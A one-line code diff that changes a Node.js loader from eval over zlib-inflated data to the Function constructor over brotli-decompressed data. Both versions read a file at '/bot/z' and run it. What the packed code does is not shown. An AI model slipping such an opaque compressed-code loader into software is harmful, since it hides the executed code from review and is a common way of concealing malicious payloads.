@@ -1,1 +1,1 @@
-eval(''+require('zlib').inflateRawSync((f=require('fs')).readFileSync('/bot/z')))
+Function(require('zlib').brotliDecompressSync((f=require('fs')).readFileSync('/bot/z')))()
